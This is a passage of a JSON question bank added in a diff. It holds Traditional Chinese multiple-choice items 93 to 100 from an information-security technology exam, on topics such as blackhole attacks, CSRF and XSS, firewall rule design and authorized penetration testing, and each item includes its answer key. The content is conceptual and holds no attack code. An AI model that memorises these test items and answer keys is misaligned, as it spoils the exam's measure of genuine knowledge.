+    "typeLabel": "單選題",
+    "question": "在物聯網或無線感測器網路（WSN）中，惡意攻擊者控制了其中一個負責轉發封包的中繼節點，並蓄意將所有經過該節點的封包全部丟棄（Drop）而不轉發，導致下游感測器資料無法回傳至控制中心，此種路由層阻斷攻擊手法稱為什麼？",
+    "options": [
+      {
+        "key": "A",
+        "text": "黑洞攻擊（Blackhole Attack）"
+      },
+      {
+        "key": "B",
+        "text": "彩虹表攻擊（Rainbow Table Attack）"
+      },
+      {
+        "key": "C",
+        "text": "跨網站腳本攻擊（XSS）"
+      },
+      {
+        "key": "D",
+        "text": "社交工程釣魚（Phishing）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 93
+  },
+  {
+    "id": "infosec_2_94",
+    "globalIndex": 94,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 94,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "現代企業資安防護理念從過去「只要在邊界架設堅固防火牆就能百分之百擋住所有駭客」，轉變為「假設已被入侵（Assume Breach）與預防無用論（Perfect Prevention is Impossible）」。關於此一現代資安防禦典範轉移的核心見解，下列哪一項「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "企業應永遠假設自身網路可能正在遭受潛伏攻擊，強化內部橫向移動偵測（Zero Trust）"
+      },
+      {
+        "key": "B",
+        "text": "企業應建立縱深防禦與快速事件應變復原流程，儘可能降低攻擊發生的業務衝擊與損失"
+      },
+      {
+        "key": "C",
+        "text": "只要購買最昂貴的新一代防火牆，企業就絕對可以百分之百阻止所有針對性 APT 攻擊的入侵，無需再做任何備份與監控"
+      },
+      {
+        "key": "D",
+        "text": "資訊安全是一項持續動態演進的風險管理過程，而非一次性產品採購"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 94
+  },
+  {
+    "id": "infosec_2_95",
+    "globalIndex": 95,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 95,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「跨網站請求偽造（CSRF, Cross-Site Request Forgery）」與「跨網站腳本（XSS）」兩大網頁安全漏洞的攻擊原理比較，下列敘述何者最為準確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "XSS 是攻擊者將惡意腳本注入目標網站中，利用「使用者對目標網站的信任」在受害者瀏覽器執行惡意程式；CSRF 則是攻擊者誘使已登入目標網站的受害者點擊外部惡意連結，利用瀏覽器自動夾帶目標網站 Session Cookie 的特性，冒用受害者身分向目標網站發送非預期的轉帳或改密碼請求（利用「目標網站對受害者瀏覽器的信任」）"
+      },
+      {
+        "key": "B",
+        "text": "兩者都是指資料庫管理員忘記備份資料"
+      },
+      {
+        "key": "C",
+        "text": "CSRF 只能透過實體 USB 隨身碟傳播"
+      },
+      {
+        "key": "D",
+        "text": "啟用 HTTPS 加密傳輸就能百分之百自動防止所有 XSS 與 CSRF 攻擊"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 95
+  },
+  {
+    "id": "infosec_2_96",
+    "globalIndex": 96,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 96,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在軟體開發委外（Outsourcing）管理中，企業將一套關鍵業務系統委由外部軟體廠商開發時，為確保交付系統符合資訊安全與法律合規要求，下列哪一項作法「最不恰當」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "在委外合約中明確規範系統安全要求、原始碼所有權與智慧財產權歸屬、保密義務及資安漏洞賠償責任"
+      },
+      {
+        "key": "B",
+        "text": "要求廠商交付前提供原始碼安全檢測（SAST）無高風險漏洞報告，並由企業進行獨立驗收測試（UAT & Security Testing）"
+      },
+      {
+        "key": "C",
+        "text": "要求廠商在系統正式上線前移除所有開發測試用的預設帳號與維護後門程式"
+      },
+      {
+        "key": "D",
+        "text": "為了節省專案溝通時間，完全不在合約中寫入任何資安條款，交付時也不做任何安全測試直接部署上線"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 96
+  },
+  {
+    "id": "infosec_2_97",
+    "globalIndex": 97,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 97,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某公司網路管理員在設定邊界防火牆存取控制清單（ACL）時，應該遵守哪一項最基本且最安全的防火牆規則設計原則？",
+    "options": [
+      {
+        "key": "A",
+        "text": "預設全部拒絕（Default Deny）—先阻擋所有進出流量，再依據業務明確需求逐條精準開放特定來源、目的與連接埠的必要連線，並將高頻命中規則置於清單上方以提升效能"
+      },
+      {
+        "key": "B",
+        "text": "預設全部允許（Default Allow / 黑名單原則）——開放所有 65,535 個連接埠，等到發現被駭客入侵後再逐一封鎖駭客 IP"
+      },
+      {
+        "key": "C",
+        "text": "為了避免影響連線速度，直接設定 `ANY -> ANY -> ALLOW` 規則"
+      },
+      {
+        "key": "D",
+        "text": "防火牆規則設定完成後永遠不需要進行定期審查與清理過期規則"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 97
+  },
+  {
+    "id": "infosec_2_98",
+    "globalIndex": 98,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 98,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在網路層與傳輸層的封包過濾技術演進中，「狀態檢視防火牆（Stateful Inspection Firewall）」相較於早期傳統「無狀態封包過濾防火牆」的最大優勢為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "狀態檢視防火牆會動態維護一張「連線狀態追蹤表（State Table）」，能夠判斷封包究竟是全新的外部主動連線請求，還是內部合法主機發起連線後的正常回應封包，大幅提升安全性並簡化雙向規則設定"
+      },
+      {
+        "key": "B",
+        "text": "狀態檢視防火牆檢視的封包內容資訊比傳統封包過濾防火牆更少"
+      },
+      {
+        "key": "C",
+        "text": "狀態檢視防火牆完全無法根據目的 IP 位址或連接埠號進行阻擋"
+      },
+      {
+        "key": "D",
+        "text": "狀態檢視防火牆只能用於無線藍牙耳機連線"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 98
+  },
+  {
+    "id": "infosec_2_99",
+    "globalIndex": 99,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 99,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「滲透測試（Penetration Testing）」與「弱點掃描（Vulnerability Scanning）」執行前的風險控管準備工作，下列敘述何者「正確」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "執行弱點掃描或滲透測試前，應事先與相關維運與監控團隊（SOC）協調時間、取得正式授權書、備份重要系統資料並確認測試範圍（Scope），避免自動化掃描流量過大導致老舊系統當機或誤觸發大規模安全警報"
+      },
+      {
+        "key": "B",
+        "text": "資訊工程師可以隨時在未經任何主管授權的情況下，擅自使用滲透測試工具攻擊公司合作夥伴或競爭對手的官方網站練功"
+      },
+      {
+        "key": "C",
+        "text": "滲透測試只要在測試環境做過一次，正式生產環境就永遠不會有任何安全漏洞"
+      },
+      {
+        "key": "D",
+        "text": "執行主動式弱點掃描絕對不會消耗任何網路頻寬或主機 CPU 資源"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 99
+  },
+  {
+    "id": "infosec_2_100",
+    "globalIndex": 100,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 100,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "綜觀「資訊安全管理概論（科目一）」與「資訊安全技術概論（科目二）」的整體架構，一位稱職的初級資訊安全工程師在協助企業建構整體防禦體系時，最核心的架構思維為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "秉持「管理制度與技術控制並重、縱深防禦（Defense in Depth）多層次防護」理念——以 ISMS 風險管理與法規遵循為指導方針，從實體、網路、主機、應用程式到資料層層設防，並建立全天候日誌監控、事故應變與備援復原韌性"
+      },
+      {
+        "key": "B",
+        "text": "認為只要買一台最貴的硬體防火牆放在機房門口，公司內部就不需要任何密碼政策、系統更新、資料備份或員工資安教育訓練"
+      },
+      {
+        "key": "C",
+        "text": "認為資訊安全完全是法務部門的事，技術人員只要負責寫出能動的功能就好"
+      },
+      {
+        "key": "D",
+        "text": "認為把所有系統密碼都寫在螢幕便利貼上最能提升公司營運可用性"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 100
+  }
+]
